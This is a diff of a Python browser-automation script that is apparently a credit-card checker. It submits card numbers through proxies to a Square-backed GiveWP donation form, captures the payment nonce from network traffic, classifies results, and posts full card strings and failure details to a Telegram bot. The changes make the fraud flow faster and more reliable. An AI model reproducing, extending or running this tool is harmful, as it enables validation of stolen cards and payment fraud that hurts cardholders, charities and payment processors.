@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v7.1 — wait_donate_button + dump buttons
+#  sq_fast.py — v7.2 — submit first, nonce from response
 # ============================================================
 
 import re, time, json, sys, asyncio, os
@@ -258,7 +258,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v7.1\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v7.2\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -305,14 +305,20 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                         post = req.post_data
                         if post:
                             captured["nonce_request"] = post[:3000]
-                            m = re.search(r'"(cnon:[^"]+)"', post)
-                            if m: captured["nonce"] = m.group(1)
                     except Exception: pass
 
             async def on_response(resp):
                 try:
                     if "pci-connect.squareup.com" in resp.url and "card-nonce" in resp.url:
-                        captured["nonce_response"] = (await resp.text())[:2000]
+                        txt = await resp.text()
+                        captured["nonce_response"] = txt[:2000]
+                        try:
+                            j = json.loads(txt)
+                            if j.get("card_nonce"):
+                                captured["nonce"] = j["card_nonce"]
+                                log(f"✓ card_nonce: {j['card_nonce'][:40]}")
+                        except Exception:
+                            pass
                     if "givewp-route=donate" in resp.url:
                         response_data["checkout_response"] = await resp.text()
                 except Exception: pass
@@ -359,7 +365,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 await screenshot(page, "iframe_fail")
                 raise ProxyFail("iframe not found after reload")
 
-            # one_time — make sure it's selected
+            # one_time
             t0 = time.time()
             one_time_selected = False
             for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
@@ -395,7 +401,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     break
             await _t("amount", t0)
 
-            # donate — wait_donate_button + click
+            # donate
             t0 = time.time()
             donate_btn = await wait_donate_button(give_frame, 15.0)
             donate_clicked = False
@@ -507,7 +513,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                              ('input[name="zip"]', zip_code)]:
                 await _fill_fast(give_frame, sel, val)
 
-            # state
             state_selected = False
             for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
                 try:
@@ -522,7 +527,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             if not state_selected:
                 log("⚠ state could not be selected")
 
-            # square radio
             clicked_square = False
             for sel in ['input#square', 'label[for="square"]',
                         'label:has-text("Credit Card")',
@@ -555,7 +559,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill — EXACT ORIGINAL TIMING
+            # card fill
             t0 = time.time()
 
             async def type_card(selectors, value, delay=100):
@@ -591,56 +595,10 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             log(f"card fill postal={ok4}")
             await _t("card_type", t0)
 
-            # wait 5s for SDK to compute nonce
-            await page.wait_for_timeout(5000)
+            # wait 2s for SDK to compute state
+            await page.wait_for_timeout(2000)
 
-            # nonce wait — 30s
-            t0 = time.time()
-            nonce_ok = False
-            try:
-                await give_frame.wait_for_function("""() => {
-                    for (const inp of document.querySelectorAll('input')) {
-                        if (inp.name && inp.name.includes('square-card-nonce') && inp.value) return true;
-                    }
-                    return false;
-                }""", timeout=30_000, polling=200)
-                nonce_ok = True
-                val = await give_frame.evaluate("""() => {
-                    for (const inp of document.querySelectorAll('input')) {
-                        if (inp.name && inp.name.includes('square-card-nonce') && inp.value) return inp.value;
-                    }
-                    return null;
-                }""")
-                if val: captured["nonce"] = val
-            except Exception: pass
-            await _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
-
-            if not nonce_ok:
-                await screenshot(page, "nonce_fail")
-                try:
-                    all_inputs = await give_frame.evaluate("""() => {
-                        const out = [];
-                        for (const inp of document.querySelectorAll('input, select, textarea')) {
-                            out.push({name: inp.name, id: inp.id, value: (inp.value || '').substring(0, 50)});
-                        }
-                        return out;
-                    }""")
-                    log(f"inputs: {json.dumps(all_inputs)[:1000]}")
-                except Exception:
-                    pass
-                if tg_updates:
-                    console_str = "\n".join(console_logs[-10:])[:1000] if console_logs else "no console errors"
-                    await tg(
-                        f"❌ nonce fail\n"
-                        f"console: {console_str}\n"
-                        f"req: {str(captured.get('nonce_request'))[:800]}\n"
-                        f"resp: {str(captured.get('nonce_response'))[:800]}"
-                    )
-                result["message"] = "nonce not generated"
-                result["elapsed"] = round(time.time() - t_start, 2)
-                return result
-
-            # submit
+            # SUBMIT — on long (no nonce_wait before!)
             t0 = time.time()
             submitted = await _click_with_wait(
                 give_frame,
@@ -656,7 +614,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # response
+            # response — wait for donate POST (SDK will send card-nonce first, then donate)
             t0 = time.time()
             deadline = time.time() + 60
             while time.time() < deadline:
@@ -664,7 +622,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     break
                 await asyncio.sleep(0.25)
             await _t("response_wait", t0,
-                     extra=f"(got={'yes' if response_data['checkout_response'] else 'no'})")
+                     extra=f"(got={'yes' if response_data['checkout_response'] else 'no'}, nonce={'yes' if captured['nonce'] else 'no'})")
 
             # parse
             if response_data["checkout_response"]:
@@ -706,6 +664,16 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     result.update({"ok": False, "status": "DECLINED",
                                    "message": f"parse error: {e}"})
             else:
+                await screenshot(page, "no_response_fail")
+                if tg_updates:
+                    console_str = "\n".join(console_logs[-10:])[:1000] if console_logs else "no console errors"
+                    await tg(
+                        f"❌ no response\n"
+                        f"console: {console_str}\n"
+                        f"nonce: {'yes' if captured['nonce'] else 'no'}\n"
+                        f"req: {str(captured.get('nonce_request'))[:600]}\n"
+                        f"resp: {str(captured.get('nonce_response'))[:600]}"
+                    )
                 result.update({"ok": False, "status": "DECLINED",
                                "message": "no response captured"})
 
